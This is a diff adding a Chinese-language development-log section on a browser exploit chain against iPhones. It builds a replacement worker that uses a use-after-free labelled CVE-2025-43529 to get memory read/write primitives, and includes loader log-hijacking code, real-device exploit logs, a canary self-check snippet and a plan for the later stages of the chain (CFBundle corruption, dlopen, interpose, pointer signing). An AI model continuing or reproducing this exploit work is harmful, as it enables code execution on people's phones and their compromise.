@@ -540,3 +540,108 @@ ploop.html  probe44308.html  task.json
 rce_loader.js  rce_module.js  rce_worker_18.7.js
 rce_module_18.5.js  rce_module_18.7.js  sbx1_main.js
 ```
+
+---
+
+## 13. 【2026-12-07 19:36】Plan A 实施记录：自建替换 worker
+
+### 13.1 做了什么
+
+用 `rce_worker.js`（43 KB 未混淆）当底座，把它的 RCE 段落换成 CVE-2025-43529，
+构建出 `rce_worker_p.js`（约 47 KB），装成 `rce_worker_18.6.js` 供加载器使用。
+
+改动点（相对 rce_worker.js 原文）：
+
+| 位置 | 改动 |
+|---|---|
+| `p.addrof / p.fakeobj / p.read64 / p.read32 / p.write64 / p.write8 / p.write16` | 整段替换为由 `buildRW(freed)` 提供的实现 |
+| `onmessage` 之前 | 插入 `__uafFoo / __uafRec / __uafWarmup / __uafRace` + `buildRW` |
+| stage1 处理开头 | `offsets`/`slide` 由字符串转 BigInt（加载器发的是字符串） |
+| `print()` | 改为 `self.postMessage({type:'log', ...})`；**去掉 XHR**（Blob URL worker 的 origin 是 null，XHR 抛 NetworkError） |
+| 其余（jitAllowList 补丁、CFBundle 损坏、栈搜索、interpose、setup_fcall） | **原样保留** |
+
+页面侧 `rce_module_18.6.js`（我的 `check_attempt`）增加：**偏移表 clone + 每项按 slide 预滑**
+（worker 端不再加 slide；`>= 0x100000000n` 的项才加），并把 `slide` 传下去。
+
+### 13.2 关键中间件：页面侧 print 接管
+
+`rce_loader.js` 的 `print()` 有双重过滤，非关键词日志全丢，导致完全瞎跑：
+
+```js
+const isErr = reportError || /stage1_failed|fatal|Failed RCE|fail|error|exception|timeout|abort|InterposeTupleAll wait timeout|module ready|rce_path|CV:|dbg\d|MOD/i.test(x);
+if (!isErr) return;                          // 第一道闸，SERVER_LOG 也救不了
+if (!SERVER_LOG && !reportError && !/^(module ready|rce_path|CV:|dbg\d|MOD)/i.test(x)) return;
+```
+
+在页面模块里把 `globalThis.print` 整个替换成「无条件上报」版（XHR 到 `/log.html`，
+前缀 `MOD`），即可看到加载器与 worker 的全部日志。**这是今天最重要的调试突破。**
+
+### 13.3 真机进展（逐步推进）
+
+```
+MOD hijackPrint installed
+module ready: rce_module_18.6.js len=191377 check_attempt=function
+check_attempt start
+MOD cve43529: pre-slid 52 offsets by 0x3028000
+MOD cve43529: handoff direct, slide=0x3028000 offsets=52
+handoff ok: iPhone16,1_21F90 keys=52 slide=50495488
+stage1 handoff posted (iPhone16,1_21F90, 52 offsets)
+MODW stage1: 52 offsets, slide=3028000
+MODW inside stage1
+MODW uaf: starting
+MODW uaf: won at attempt 0          <-- UAF 在 worker 里成功赢得竞态
+MODW uaf: buildRW null              <-- 但原语构建失败（canary 自检不过）
+```
+
+**结论**：链路骨架、类型转换、slide 预算、消息协议全部打通；
+UAF 在 worker 上下文里**能赢**；卡在 `buildRW` 的 canary 自检。
+
+### 13.4 buildRW 的 canary 自检（待修）
+
+```js
+var canary=[1.1,2.2,3.3];
+var ca = addrof(canary);
+var cbf = read64(ca + 8n);       // canary 的 butterfly
+var e0  = read64(cbf);           // 应为 1.1 的位模式
+var ok  = (e0 === 0x3ff199999999999an);
+if (!ok) return null;
+```
+
+已在 worker 副本里加入分段诊断（`MODW chk ...`），下一次运行可定位到具体哪一环：
+- `addrof(canary)` 返回值是否像堆指针
+- `butterfly` 是否指向合理位置
+- `e0` 是否等于 `0x3ff199999999999a`
+
+**可能原因（按可能性排序）**：
+1. worker 堆布局与页面不同，`scribble_element` 的 0x20 间距探测失败
+2. `structureID` 常量 `0x0108240700006000` 在 worker 上下文里不适用
+3. GC 在 buildRW 执行期间移动了对象（尚未关 GC）
+
+### 13.5 另一个问题：跑几分钟后页面静默死亡
+
+日志停在 `MODW inside stage1` 之后，无崩溃报告（JetsamEvent 也没新增）。
+UAF 的 `ArrayBuffer(0x80_0000)` 喷 8MB，反复多轮会触发 `per-process-limit`。
+
+**缓解方向**：
+- 降低 `__uafFoo` 里 `allocCount` 的实际用量（当前 race 里最多 5 块 = 40MB/次）
+- 减少 `__uafReclaimed` 的累积（已 splice，但 4000 项 × 5 元素仍在）
+- 把 UAF 触发次数上限压低，失败就快速放弃重来
+
+### 13.6 当前文件状态
+
+```
+可改（立即生效）：
+  rce_worker_18.6.js     = rce_worker_p.js（自建替换 worker）
+  rce_worker_p.js        源
+  rce_module_18.6.js     = rce_module_cve43529.js（页面模块，含预滑动 + print 接管）
+  index.html             已去掉 120s 自动 reload
+不可改（.enc 覆盖供给）：
+  rce_loader.js / rce_module.js / rce_worker_18.7.js / rce_module_18.5&18.7.js / sbx1_main.js
+```
+
+### 13.7 下一步
+
+1. 看 `MODW chk` 诊断输出，定位 buildRW 失败在哪一环
+2. 修好后应立即看到 `MODW prims ready, slide=3028000` → `prepare_dlopen_workers`
+3. 之后是 context 遍历 → CFBundle 损坏 → 两次 dlopen → interpose → `sign_pointers` → `setup_fcall`
+4. 注意内存：每轮控制在 100MB 以内，避免 jetsam
